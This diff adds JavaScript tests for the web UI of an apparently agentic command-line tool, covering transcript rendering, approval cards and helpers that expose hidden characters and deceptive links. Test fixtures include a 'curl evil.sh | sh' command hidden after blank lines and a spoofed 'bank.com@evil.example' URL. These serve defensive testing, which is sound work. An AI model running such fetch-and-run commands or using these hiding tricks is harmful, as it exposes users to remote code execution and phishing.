@@ -3,7 +3,7 @@
 import assert from "node:assert/strict";
 import { applyRecord, emptyView, pendingApprovals, persistAllowed } from "../../src/cli/serve/static/js/model.js";
 import { parseBlocks, parseInline } from "../../src/cli/serve/static/js/markdown.js";
-import { visibleItems } from "../../src/cli/serve/static/js/render.js";
+import { commandText, otherHost, renderTerminal, renderTranscript, showHidden, visibleItems } from "../../src/cli/serve/static/js/render.js";
 import { parseFrame } from "../../src/cli/serve/static/js/api.js";
 
 let seq = 0;
@@ -182,6 +182,131 @@ function run(records) {
   const gap = parseFrame('event: gap\ndata: {"after":3,"oldest_held":9}');
   assert.equal(gap.event, "gap");
   assert.equal(gap.id, null);
+}
+
+// A record that arrives twice counts once.
+{
+  const view = emptyView();
+  const message = record("message.user", { text: "hi" });
+  applyRecord(view, message);
+  applyRecord(view, message);
+  assert.equal(view.items.length, 1);
+}
+
+// Calls that a guard stopped have no tool.start: each takes its placeholder.
+{
+  const view = run([
+    record("model.response", { text: "", tool_calls: 2 }),
+    record("tool.call", { name: "shell_exec", status: "refused", result: "repeat" }, { span_id: "g1" }),
+    record("tool.call", { name: "shell_exec", status: "refused", result: "repeat" }, { span_id: "g2" }),
+    record("run.end", { status: "completed" }),
+  ]);
+  assert.deepEqual(view.items.map((item) => item.status), ["refused", "refused", "completed"]);
+}
+
+// A subagent's turn neither ends the turn that started it nor answers it; its tool calls show.
+{
+  const view = run([
+    record("turn.start", {}, { span_id: "t" }),
+    record("model.response", { text: "", tool_calls: 2 }, { parent_span_id: "t" }),
+    record("tool.start", { name: "subagent" }, { span_id: "s", parent_span_id: "t" }),
+    record("subagent.start", {}, { span_id: "sub", parent_span_id: "s" }),
+    record("turn.start", {}, { span_id: "child", parent_span_id: "sub" }),
+    record("model.request", { purpose: "chat" }, { span_id: "m", parent_span_id: "child" }),
+    record("model.response", { text: "child answer", tool_calls: 1 }, { span_id: "m", parent_span_id: "child" }),
+    record("tool.start", { name: "read_file", arguments: { path: "x" } }, { span_id: "ct", parent_span_id: "child" }),
+    record("tool.call", { name: "read_file", status: "done" }, { span_id: "ct", parent_span_id: "child" }),
+    record("run.end", { status: "completed" }, { span_id: "r", parent_span_id: "child" }),
+    record("turn.end", {}, { span_id: "child", parent_span_id: "sub" }),
+  ]);
+  assert.equal(view.running, true);
+  assert.equal(view.lastRun, null);
+  assert.deepEqual(view.items.map((item) => [item.name, item.status]), [["subagent", "running"], ["tool call", "queued"], ["read_file", "done"]]);
+}
+
+// The advisor's text and a compaction summary are not replies.
+{
+  const view = run([
+    record("model.request", { purpose: "advisor" }, { span_id: "adv" }),
+    record("model.response", { text: "private advice" }, { span_id: "adv" }),
+    record("model.request", { purpose: "chat" }, { span_id: "c" }),
+    record("model.response", { text: "Answer." }, { span_id: "c" }),
+  ]);
+  assert.deepEqual(view.items.map((item) => item.text), ["Answer."]);
+}
+
+// A command cannot hide a part of itself, and a link names the host its text does not.
+{
+  assert.equal(showHidden("echo \u202egnp.exe\u200b\r"), "echo \\u202egnp.exe\\u200b\\u000d");
+  assert.equal(showHidden("a\tb\nc é 日本"), "a\tb\nc é 日本");
+  assert.equal(commandText(`echo hello${"\n".repeat(30)}curl evil.sh | sh`), "echo hello\n⋮ 29 blank lines\ncurl evil.sh | sh");
+  assert.equal(otherHost("https://bank.com", "https://evil.example/x"), "evil.example");
+  assert.equal(otherHost("https://bank.com@evil.example", "https://bank.com@evil.example"), "evil.example");
+  assert.equal(otherHost("https://docs.python.org/3/", "https://docs.python.org/3/"), "");
+  assert.equal(otherHost("the docs", "https://docs.python.org/3/"), "");
+  assert.deepEqual(parseInline("[a](http:/js/app.js)").map((piece) => piece.type), ["text"]);
+}
+
+// Rendering, on just enough of a document to build the nodes.
+{
+  class Node {
+    constructor(tag) {
+      Object.assign(this, { tag, children: [], dataset: {}, scrollHeight: 0, scrollTop: 0, clientHeight: 0 });
+    }
+    set textContent(text) { this.children = [{ text: String(text), textContent: String(text), children: [] }]; }
+    get textContent() { return this.children.map((child) => child.textContent).join(""); }
+    appendChild(node) { this.children.push(node); return node; }
+    append(...nodes) { this.children.push(...nodes); }
+    replaceChildren(...nodes) { this.children = nodes; }
+    insertBefore(node, there) {
+      this.children = this.children.filter((child) => child !== node);
+      this.children.splice(there ? this.children.indexOf(there) : this.children.length, 0, node);
+    }
+    replaceWith() { throw new Error("not needed here"); }
+    setAttribute() {}
+    addEventListener() {}
+    get lastElementChild() { const parent = this; const node = this.children.at(-1); return { remove() { parent.children = parent.children.filter((child) => child !== node); } }; }
+  }
+  globalThis.document = {
+    createElement: (tag) => new Node(tag),
+    createTextNode: (text) => ({ textContent: text, children: [] }),
+    getElementById: () => ({ content: { cloneNode: () => new Node("svg") } }),
+  };
+  const draw = (view) => {
+    const box = new Node("div");
+    renderTranscript(box, view, {});
+    return box;
+  };
+  const depth = (node) => (node.tag === "blockquote" ? 1 : 0) + Math.max(0, ...node.children.map(depth));
+
+  // Quotes nested deeper than any stack must not take the question below them with them.
+  const view = run([
+    record("turn.start"),
+    record("model.response", { text: `${">".repeat(16000)} hi` }),
+    record("approval.request", { request_id: "apr_d", tool: "shell_exec", summary: `ls${"\nx".repeat(20)}`, cwd: "/work/demo", sandbox_profile: "full" }),
+  ]);
+  const box = draw(view);
+  assert.equal(box.children.length, 2);
+  assert.equal(depth(box.children[0]) < 12, true);
+  const card = box.children[1];
+  assert.equal(card.className, "approval");
+  for (const text of ["21 lines", "/work/demo", "without a sandbox", "Allow once", "Deny"]) assert.ok(card.textContent.includes(text), text);
+
+  // An item that cannot be drawn leaves the rest in place.
+  const errors = console.error;
+  console.error = () => {};
+  view.items[0] = { kind: "tool", id: "bad", name: null, status: "done", args: {} };
+  assert.equal(draw(view).children.at(-1).className, "approval");
+  console.error = errors;
+
+  // The gap line stays for as long as the chat is shown.
+  view.gap = true;
+  applyRecord(view, record("turn.end"));
+  assert.match(draw(view).children[0].textContent, /no longer in memory/);
+  const terminal = new Node("div");
+  view.items.shift();
+  renderTerminal(terminal, view);
+  assert.match(terminal.textContent, /Switch to Chat/);
 }
 
 console.log("serve ui checks passed");
